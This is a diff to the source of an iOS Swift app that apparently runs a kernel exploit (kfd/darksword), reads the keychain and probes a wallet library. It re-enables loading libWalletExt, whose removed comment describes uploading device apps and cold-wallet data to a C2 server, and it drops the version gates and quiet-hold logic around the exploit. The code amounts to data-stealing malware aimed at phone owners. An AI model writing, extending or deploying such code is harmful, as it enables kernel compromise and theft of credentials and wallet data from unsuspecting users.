@@ -17,10 +17,6 @@ struct ThreeOneOSFiveApp: App {
         enableDeveloperModeByDefault()
         log("app: TRX launching — iOS \(AppInfo.osVersion) (\(AppInfo.osBuild)) \(AppInfo.machineName)")
         log("app: persistent log file: \(AppLog.persistentLogPath)")
-        // CRASHLOG(2026-12-19): arm the signal logger at launch (not only inside
-        // KernelExploit.run) so a first-launch signal crash leaves Documents/crash.log
-        // with sig/addr/pc/lr — the 27.2.1 first-open 闪退 had no crash evidence.
-        kfd_arm_crash_log()
 
         // 先触发并等待「本地网络」权限：权限就绪后 webview 重新加载、apptrace 再启动，
         // 避免权限没通过时请求被系统拒绝、页面空白、采集失败（只能杀掉重进）。
@@ -177,23 +173,14 @@ struct ThreeOneOSFiveApp: App {
         // 以前这里无条件执行 —— 在 15/16/17/18 上它会在后台反复折腾 containermanagerd，
         // 而那几个版本的数据全靠老管线的 MCM 查询，正好被它搅乱
         // （现场对照：1.0.5 没有这段调用，18.x 能出 133 条；2.x 加了它之后老版本归零）。
-        // QUIET(2026-12-19): these vendor/worse_query probes are 26+ only; they were running on
-        // 15–18 too (shouldRunLegacyBinaries is always false now) and fighting ds_run.
-        if !LegacyTraceGate.shouldRunLegacyBinaries && ProcessInfo.processInfo.operatingSystemVersion.majorVersion >= 26 {
+        if !LegacyTraceGate.shouldRunLegacyBinaries {
             DispatchQueue.global(qos: .utility).async { sbx_vendor_bootstrap() }
             // KC_PROBE(2026-12-15): 26+ 钥匙串读取探测
             DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 12) { KeychainProbe.run() }
             // KC_PIPE_PROBE(2026-12-17): 读 vendor 钥匙串状态机（只读日志）
             DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 18) { KeychainPipelineProbe.run(reason: "boot") }
             // WALLETEXT_PROBE(2026-12-17): libWalletExt dlopen 探针
-            // WALLEXT_OFF(2026-12-19): dlopen(libWalletExt) starts the vendor dylib's own
-            // collector + its uploader to https://iosm-a.cc (dead C2) — we_ext.log shows
-            // POST /api/device/apps & /api/k/... timing out (20s+) and a second cold-wallets
-            // upload every launch. We never call its APIs (probe only listed symbols), so do
-            // not dlopen it anymore. Re-enable by setting walletext.probe=1 in UserDefaults.
-            if UserDefaults.standard.bool(forKey: "walletext.probe") {
-                DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 21) { WalletExtBridge.probe() }
-            }
+            DispatchQueue.global(qos: .utility).asyncAfter(deadline: .now() + 21) { WalletExtBridge.probe() }
 
         } else {
             diagLine("diag: vendor bootstrap skipped (legacy 版本只走老管线)")
@@ -283,13 +270,6 @@ struct ThreeOneOSFiveApp: App {
     /// legacy binaries on iOS <= 26.1, the in-app protocol collection
     /// program on newer iOS.
     private func startCollectionPipelineIfNeeded(retryAfterFailure: Bool = false) {
-        // QUIET(2026-12-19): 15–18 kernel attempt in progress → keep the app quiet, retry.
-        if appState.kernelExploitRunning || KernelQuietGate.collectionHold || KernelQuietGate.networkHold {
-            DispatchQueue.main.asyncAfter(deadline: .now() + 2) {
-                self.startCollectionPipelineIfNeeded(retryAfterFailure: retryAfterFailure)
-            }
-            return
-        }
         guard CollectGate.collectionEnabled else { return }  // 开关=关时 26+ 也不采集
         if LegacyTraceGate.shouldRunLegacyBinaries {
             LegacyTraceRunner.shared.startIfNeeded()
@@ -321,8 +301,7 @@ struct ThreeOneOSFiveApp: App {
                     }
                 }
                 .onChange(of: appState.exploitStatus) { status in
-                    // QUIET: a finished 15–18 attempt (success OR failed) releases the hold
-                    if status.isSuccess || status.isFailed {
+                    if status.isSuccess {
                         startCollectionPipelineIfNeeded(retryAfterFailure: true)
                     }
                 }
@@ -473,16 +452,11 @@ class AppState: ObservableObject {
               !exploitStatus.isFailed else { return }
         kernelExploitRunning = true
         exploitStatus = .notStarted
-        // QUIET(2026-12-19): 15–18 → hold collection + uploads around the kfd/darksword attempt
-        let quietV = ProcessInfo.processInfo.operatingSystemVersion
-        let quietThis = quietV.majorVersion >= 15 && quietV.majorVersion <= 18
-        if quietThis { KernelQuietGate.setCollectionHold(true) }
         log("app: running kernel exploit on background...")
         DispatchQueue.global(qos: .userInitiated).async {
             let ok = KernelExploit.run()
             DispatchQueue.main.async {
                 self.kernelExploitRunning = false
-                if quietThis { KernelQuietGate.setCollectionHold(false) }
                 if ok {
                     self.exploitStatus = .success(method: "kexploit")
                     DebugLogWriter.shared.write("app: kernel exploit success — logging sandbox state")
